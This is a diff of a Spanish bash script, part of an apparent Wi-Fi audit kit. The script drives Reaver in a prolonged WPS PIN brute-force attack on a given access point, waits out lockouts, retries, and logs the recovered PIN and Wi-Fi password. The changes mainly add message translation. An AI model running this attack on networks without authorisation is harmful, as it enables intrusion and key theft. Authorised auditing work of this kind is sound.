@@ -21,17 +21,21 @@
 # =============================================================================
 set -u
 
+SCRIPT_DIR=$(dirname -- "$(readlink -f -- "${BASH_SOURCE[0]}")")
+source "$SCRIPT_DIR/i18n.sh"
+i18n_cargar
+
 INTERFAZ=; BSSID=; CANAL=; INTENTOS_RONDA=10; RETARDO=15
 ESPERA_BLOQUEO=900; RONDAS_MAX=24; SESION=; SALIDA_DIR=; SECO=0
 
-uso(){ sed -n '2,24p' "$0" | sed 's/^# \{0,1\}//'; exit 0; }
+uso(){ _aux_text=; t _aux_text aux.run_reaver_largo.help '============================================================================={newline}run_reaver_largo.sh — ataque WPS PIN prolongado con Reaver (kit-auditoria){newline}============================================================================={newline}AVISO LEGAL: enviar PINs WPS a un router que no es tuyo o que no tienes{newline}autorización expresa para auditar es ilegal en España (arts. 197 y 264 CP,{newline}LSSI 34/2002), aunque no aciertes. "Solo era una prueba" no exime.{newline}El PIN y la PSK que aparezcan quedan en los logs locales: no los subas a{newline}ningún repositorio.{newline}{newline}Estrategia prolongada:{newline}  - Cada ronda envía --intentos-ronda PINs con retardo --retardo s entre ellos.{newline}  - Si el AP se BLOQUEA (rate limiting), espera --espera-bloqueo s y vuelve a{newline}    probar con una sonda de 1 intento; si sigue bloqueado, espera otra vez.{newline}  - Si la ronda termina sin PIN y sin bloqueo, encadena otra ronda.{newline}  - Para al encontrar el PIN, al alcanzar --rondas-max, o con Ctrl-C{newline}    (guarda el progreso: Reaver recuerda el último PIN probado en --session).{newline}{newline}Uso: sudo ./run_reaver_largo.sh --interfaz wlan0mon --bssid AA:BB:... --canal N{newline}     (la interfaz debe estar ya en modo monitor; usa run_wps_scan.sh como guía){newline}============================================================================={newline}set -u{newline}{newline}INTERFAZ=; BSSID=; CANAL=; INTENTOS_RONDA=10; RETARDO=15' newline $'\n'; printf '%s\n' "$_aux_text"; exit 0; }
 
 while [ $# -gt 0 ]; do
   case "$1" in
     --help|-h) uso;;
     --dry-run) SECO=1; shift;;
     --interfaz|--bssid|--canal|--intentos-ronda|--retardo|--espera-bloqueo|--rondas-max|--sesion|--salida)
-      [ $# -ge 2 ] && [[ "${2:-}" != --* ]] || { echo "[-] falta valor para $1" >&2; exit 2; }
+      [ $# -ge 2 ] && [[ "${2:-}" != --* ]] || { { _aux_text= ; t _aux_text reaver.args.missing_value 'falta valor para {value}' value "$1"; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
       case "$1" in
         --interfaz) INTERFAZ=$2;; --bssid) BSSID=$2;; --canal) CANAL=$2;;
         --intentos-ronda) INTENTOS_RONDA=$2;; --retardo) RETARDO=$2;;
@@ -39,23 +43,23 @@ while [ $# -gt 0 ]; do
         --sesion) SESION=$2;; --salida) SALIDA_DIR=$2;;
       esac
       shift 2;;
-    *) echo "[-] opción desconocida: $1" >&2; exit 2;;
+    *) { _aux_text= ; t _aux_text reaver.args.unknown 'opción desconocida: {value}' value "$1"; echo '[-] '"$_aux_text"''; } >&2; exit 2;;
   esac
 done
 
-[[ "$INTERFAZ" =~ ^[A-Za-z0-9_.-]+$ ]] || { echo "[-] indica --interfaz válida" >&2; exit 2; }
-[[ "$BSSID" =~ ^([[:xdigit:]]{2}:){5}[[:xdigit:]]{2}$ ]] || { echo "[-] --bssid inválido" >&2; exit 2; }
+[[ "$INTERFAZ" =~ ^[A-Za-z0-9_.-]+$ ]] || { { _aux_text= ; t _aux_text reaver.args.interface 'indica --interfaz válida'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
+[[ "$BSSID" =~ ^([[:xdigit:]]{2}:){5}[[:xdigit:]]{2}$ ]] || { { _aux_text= ; t _aux_text reaver.args.bssid '--bssid inválido'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
 BSSID=${BSSID^^}
 for nombre in CANAL INTENTOS_RONDA RETARDO ESPERA_BLOQUEO RONDAS_MAX; do
   valor=${!nombre}
-  [[ "$valor" =~ ^[0-9]+$ ]] && [ "${#valor}" -le 5 ] || { echo "[-] $nombre debe ser un entero" >&2; exit 2; }
+  [[ "$valor" =~ ^[0-9]+$ ]] && [ "${#valor}" -le 5 ] || { { _aux_text= ; t _aux_text reaver.args.integer '{value} debe ser un entero' value "$nombre"; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
   printf -v "$nombre" '%d' "$((10#$valor))"
 done
-[ "$CANAL" -ge 1 ] && [ "$CANAL" -le 233 ] || { echo "[-] canal fuera de 1..233" >&2; exit 2; }
-[ "$INTENTOS_RONDA" -ge 1 ] && [ "$INTENTOS_RONDA" -le 200 ] || { echo "[-] --intentos-ronda fuera de 1..200" >&2; exit 2; }
-[ "$RETARDO" -ge 1 ] && [ "$RETARDO" -le 300 ] || { echo "[-] --retardo fuera de 1..300 s" >&2; exit 2; }
-[ "$ESPERA_BLOQUEO" -ge 60 ] && [ "$ESPERA_BLOQUEO" -le 7200 ] || { echo "[-] --espera-bloqueo fuera de 60..7200 s" >&2; exit 2; }
-[ "$RONDAS_MAX" -ge 1 ] && [ "$RONDAS_MAX" -le 500 ] || { echo "[-] --rondas-max fuera de 1..500" >&2; exit 2; }
+[ "$CANAL" -ge 1 ] && [ "$CANAL" -le 233 ] || { { _aux_text= ; t _aux_text reaver.args.channel 'canal fuera de 1..233'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
+[ "$INTENTOS_RONDA" -ge 1 ] && [ "$INTENTOS_RONDA" -le 200 ] || { { _aux_text= ; t _aux_text reaver.args.attempts '--intentos-ronda fuera de 1..200'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
+[ "$RETARDO" -ge 1 ] && [ "$RETARDO" -le 300 ] || { { _aux_text= ; t _aux_text reaver.args.delay '--retardo fuera de 1..300 s'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
+[ "$ESPERA_BLOQUEO" -ge 60 ] && [ "$ESPERA_BLOQUEO" -le 7200 ] || { { _aux_text= ; t _aux_text reaver.args.lock_wait '--espera-bloqueo fuera de 60..7200 s'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
+[ "$RONDAS_MAX" -ge 1 ] && [ "$RONDAS_MAX" -le 500 ] || { { _aux_text= ; t _aux_text reaver.args.rounds '--rondas-max fuera de 1..500'; echo '[-] '"$_aux_text"''; } >&2; exit 2; }
 
 buscar_bin(){
   local n=$1 c
@@ -68,15 +72,17 @@ buscar_bin(){
 }
 
 if [ "$SECO" -eq 1 ]; then
-  echo "Plan: Reaver prolongado contra $BSSID canal $CANAL por $INTERFAZ"
-  echo "  rondas de $INTENTOS_RONDA PINs · retardo ${RETARDO}s · espera si bloqueo ${ESPERA_BLOQUEO}s · máximo $RONDAS_MAX rondas"
-  echo "  sesión de progreso: ${SESION:-automática en el directorio de salida}; PIN y PSK quedan en los logs"
+  { _aux_text= ; t _aux_text reaver.plan.heading 'Reaver prolongado contra {value} canal {detail} por {extra}' value "$BSSID" detail "$CANAL" extra "$INTERFAZ"; echo 'Plan: '"$_aux_text"''; }
+  { _aux_text= ; t _aux_text reaver.plan.limits 'rondas de {value} PINs · retardo {detail}s · espera si bloqueo {extra}s · máximo {context} rondas' value "$INTENTOS_RONDA" detail "${RETARDO}" extra "${ESPERA_BLOQUEO}" context "$RONDAS_MAX"; echo '  '"$_aux_text"''; }
+  _aux_default_session=
+  t _aux_default_session reaver.plan.default_session 'automática en el directorio de salida'
+  { _aux_text= ; t _aux_text reaver.plan.session 'sesión de progreso: {value}; PIN y PSK quedan en los logs' value "${SESION:-$_aux_default_session}"; echo '  '"$_aux_text"''; }
   exit 0
 fi
 
-[[ $EUID -eq 0 ]] || { echo "[-] ejecuta con sudo" >&2; exit 1; }
-REAVER=$(buscar_bin reaver) || { echo "[-] falta reaver (o añade ~/.local/bin al PATH)" >&2; exit 1; }
-ip link show "$INTERFAZ" >/dev/null 2>&1 || { echo "[-] no existe $INTERFAZ; ponla antes en modo monitor" >&2; exit 1; }
+[[ $EUID -eq 0 ]] || { { _aux_text= ; t _aux_text reaver.check.root 'ejecuta con sudo'; echo '[-] '"$_aux_text"''; } >&2; exit 1; }
+REAVER=$(buscar_bin reaver) || { { _aux_text= ; t _aux_text reaver.check.missing 'falta reaver (o añade ~/.local/bin al PATH)'; echo '[-] '"$_aux_text"''; } >&2; exit 1; }
+ip link show "$INTERFAZ" >/dev/null 2>&1 || { { _aux_text= ; t _aux_text reaver.check.interface 'no existe {value}; ponla antes en modo monitor' value "$INTERFAZ"; echo '[-] '"$_aux_text"''; } >&2; exit 1; }
 
 usuario=${SUDO_USER:-${USER:-root}}
 if [ -z "$SALIDA_DIR" ]; then
@@ -105,15 +111,15 @@ analizar(){ # $1=log -> imprime ENCONTRADO|BLOQUEADO|INCONCLUYENTE
   fi
 }
 
-echo "[i] ataque prolongado a $BSSID (canal $CANAL) por $INTERFAZ"
-echo "[i] rondas de $INTENTOS_RONDA · retardo ${RETARDO}s · espera-bloqueo ${ESPERA_BLOQUEO}s · máx $RONDAS_MAX rondas"
-echo "[i] logs (privados, 0700): $SALIDA_DIR"
+{ _aux_text= ; t _aux_text reaver.run.heading 'ataque prolongado a {value} (canal {detail}) por {extra}' value "$BSSID" detail "$CANAL" extra "$INTERFAZ"; echo '[i] '"$_aux_text"''; }
+{ _aux_text= ; t _aux_text reaver.run.limits 'rondas de {value} · retardo {detail}s · espera-bloqueo {extra}s · máx {context} rondas' value "$INTENTOS_RONDA" detail "${RETARDO}" extra "${ESPERA_BLOQUEO}" context "$RONDAS_MAX"; echo '[i] '"$_aux_text"''; }
+{ _aux_text=; t _aux_text reaver.run.logs 'logs (privados, 0700): {path}' path "$SALIDA_DIR"; echo '[i] '"$_aux_text"; }
 
 ronda=1
 while [ "$ronda" -le "$RONDAS_MAX" ]; do
-  [ "$INT" -eq 1 ] && { echo "[i] interrumpido; el progreso queda en la sesión"; exit 130; }
+  [ "$INT" -eq 1 ] && { { _aux_text= ; t _aux_text reaver.run.interrupted 'interrumpido; el progreso queda en la sesión'; echo '[i] '"$_aux_text"''; }; exit 130; }
   log="$SALIDA_DIR/ronda_$(printf '%03d' "$ronda").log"
-  echo "[i] ronda $ronda/$RONDAS_MAX → $log"
+  { _aux_text=; t _aux_text reaver.run.round 'ronda {round}/{max} → {path}' round "$ronda" max "$RONDAS_MAX" path "$log"; echo '[i] '"$_aux_text"; }
   orden=("$REAVER" -i "$INTERFAZ" -b "$BSSID" -c "$CANAL" -g "$INTENTOS_RONDA" \
          -d "$RETARDO" -l 120)
   # reaver reanuda con -s <BSSID>.wps; sin sesión previa, la creará en el cwd
@@ -125,10 +131,10 @@ while [ "$ronda" -le "$RONDAS_MAX" ]; do
   estado=$(analizar "$log")
   case "$estado" in
     ENCONTRADO)
-      echo "[+] PIN y PSK registrados en $log (valores privados; no los compartas)"
+      { _aux_text= ; t _aux_text reaver.run.found 'PIN y PSK registrados en {value} (valores privados; no los compartas)' value "$log"; echo '[+] '"$_aux_text"''; }
       exit 0;;
     BLOQUEADO)
-      echo "[!] AP bloqueado; esperando ${ESPERA_BLOQUEO}s antes de reintentar"
+      { _aux_text= ; t _aux_text reaver.run.locked 'AP bloqueado; esperando {value}s antes de reintentar' value "${ESPERA_BLOQUEO}"; echo '[!] '"$_aux_text"''; }
       # espera fraccionada para responder a Ctrl-C
       restante=$ESPERA_BLOQUEO
       while [ "$restante" -gt 0 ] && [ "$INT" -eq 0 ]; do
@@ -136,10 +142,10 @@ while [ "$ronda" -le "$RONDAS_MAX" ]; do
       done
       ;;
     INCONCLUYENTE)
-      echo "[!] ronda sin PIN y sin bloqueo; encadenando siguiente ronda"
+      { _aux_text= ; t _aux_text reaver.run.inconclusive 'ronda sin PIN y sin bloqueo; encadenando siguiente ronda'; echo '[!] '"$_aux_text"''; }
       ;;
   esac
   ronda=$((ronda + 1))
 done
-echo "[-] sin PIN tras $RONDAS_MAX rondas; revisa $SALIDA_DIR y reanuda con --sesion $SESION"
+{ _aux_text= ; t _aux_text reaver.run.finished 'sin PIN tras {value} rondas; revisa {detail} y reanuda con --sesion {extra}' value "$RONDAS_MAX" detail "$SALIDA_DIR" extra "$SESION"; echo '[-] '"$_aux_text"''; }
 exit 1
